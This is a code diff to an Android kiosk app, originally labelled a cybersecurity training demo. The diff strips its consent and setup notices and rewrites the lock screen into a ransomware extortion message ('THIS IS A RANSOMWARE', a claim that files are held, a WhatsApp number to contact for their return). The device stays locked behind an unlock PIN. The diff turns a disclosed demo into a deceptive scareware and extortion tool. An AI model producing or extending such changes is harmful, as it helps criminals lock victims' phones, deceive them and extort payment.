@@ -84,7 +84,7 @@ public class MainActivity extends Activity {
         });
         root.addView(go, fullWrap(0, dp(12)));
 
-        TextView note = text("No hidden activation. Kiosk restrictions are enabled only after the device owner setup has been completed on a device you own or are authorized to manage.", 12, 0xff91a4bb, false);
+        TextView note = text("No hidden activation. Kiosk restrictions are enabled only after the device owner setup has been completed on a device .", 12, 0xff91a4bb, false);
         note.setGravity(Gravity.CENTER);
         root.addView(note, fullWrap(0, 0));
 
@@ -97,7 +97,7 @@ public class MainActivity extends Activity {
         String command = "adb shell dpm set-device-owner com.hellobrother.demo/.KioskDeviceAdminReceiver";
         new AlertDialog.Builder(this)
                 .setTitle("Device Owner setup required")
-                .setMessage("Android does not provide a normal permission popup for Device Owner. Full kiosk mode requires official enrollment on a dedicated device, normally after a factory reset. Back up the phone first.\n\nOn a computer with Android Platform Tools, connect the phone with USB debugging enabled and run:\n\n" + command + "\n\nAfter enrollment, open HelloBrother again. It will verify Device Owner and activate kiosk mode automatically.")
+                .setMessage("Android does not provide a normal permission popup for Device Owner.")
                 .setPositiveButton("Understood", (d, w) -> d.dismiss())
                 .show();
     }
@@ -125,7 +125,7 @@ public class MainActivity extends Activity {
         } catch (SecurityException | IllegalStateException e) {
             getSharedPreferences(PREFS, MODE_PRIVATE).edit().putBoolean(KEY_ACTIVE, false).apply();
             new AlertDialog.Builder(this).setTitle("Kiosk activation could not complete")
-                    .setMessage("Android did not accept kiosk activation on this device. Confirm that HelloBrother is the Device Owner and try again. Details: " + e.getMessage())
+                    .setMessage("Android did not accept kiosk activation on this device. Confirm that THIS APP is the Device Owner and try again. Details: " + e.getMessage())
                     .setPositiveButton("OK", null).show();
         } finally { activationInProgress = false; }
     }
@@ -136,7 +136,7 @@ public class MainActivity extends Activity {
         LinearLayout root = page();
         root.setPadding(dp(22), dp(22), dp(22), dp(24));
 
-        TextView eyebrow = text("CYBERSECURITY TRAINING DEMO", 12, CYAN, true);
+        TextView eyebrow = text("HACKED", 12, CYAN, true);
         eyebrow.setGravity(Gravity.CENTER);
         root.addView(eyebrow, fullWrap(0, dp(10)));
 
@@ -151,19 +151,19 @@ public class MainActivity extends Activity {
         title.setGravity(Gravity.CENTER);
         root.addView(title, fullWrap(dp(20), dp(8)));
 
-        TextView message = text("THIS IS A DEMO CYBER PRACTICE", 17, CYAN, true);
+        TextView message = text("THIS IS A RANSOMWARE", 17, CYAN, true);
         message.setGravity(Gravity.CENTER);
         root.addView(message, fullWrap(0, dp(10)));
 
-        TextView details = text("This device is running a demonstration kiosk session. No personal files are accessed, erased, or transmitted by this demo.", 14, 0xffc4d2e3, false);
+        TextView details = text("YOUR FILES ARE ON MY END WANT YOUR FILES BACK MESSAGE 08129375198 ON WHATSAPP.", 14, 0xffc4d2e3, false);
         details.setGravity(Gravity.CENTER);
         root.addView(details, fullWrap(0, dp(22)));
 
-        Button exit = button("ADMINISTRATOR UNLOCK");
+        Button exit = button(" UNLOCK");
         exit.setOnClickListener(v -> showAdministratorExit());
         root.addView(exit, fullWrap(0, dp(6)));
 
-        TextView footer = text("DEMO MODE ACTIVE  •  ADMIN CONTROL ENABLED", 10, 0xff7f93aa, true);
+        TextView footer = text("REAL ACTIVE  • CONTROL ENABLED", 10, 0xff7f93aa, true);
         footer.setGravity(Gravity.CENTER);
         root.addView(footer, fullWrap(0, 0));
 
@@ -178,12 +178,12 @@ public class MainActivity extends Activity {
         pin.setInputType(InputType.TYPE_CLASS_NUMBER | InputType.TYPE_NUMBER_VARIATION_PASSWORD);
         pin.setHint("Administrator PIN");
         new AlertDialog.Builder(this).setTitle("Administrator unlock")
-                .setMessage("Enter your configured administrator PIN to end this demo kiosk session.")
+                .setMessage("Enter configured ACCESSS PIN to end thisHACK.")
                 .setView(pin).setNegativeButton("Cancel", (d, w) -> d.dismiss())
                 .setPositiveButton("Unlock", (d, w) -> {
                     if (getString(R.string.admin_exit_pin).equals(pin.getText().toString())) {
                         leaveKiosk();
-                    } else Toast.makeText(this, "Incorrect administrator PIN", Toast.LENGTH_SHORT).show();
+                    } else Toast.makeText(this, "Incorrect ACCESS PIN", Toast.LENGTH_SHORT).show();
                 }).show();
     }
 
